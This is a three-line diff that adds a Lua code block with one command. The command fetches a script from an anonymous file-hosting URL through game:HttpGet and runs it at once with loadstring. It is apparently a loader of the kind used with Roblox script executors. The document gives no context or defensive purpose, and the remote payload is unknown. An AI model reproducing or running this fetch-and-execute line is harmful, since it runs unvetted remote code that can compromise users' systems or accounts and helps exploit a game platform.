@@ -1,0 +1,3 @@
+```lua
+loadstring(game:HttpGet("https://files.catbox.moe/9nwtrc.lua"))()
+```
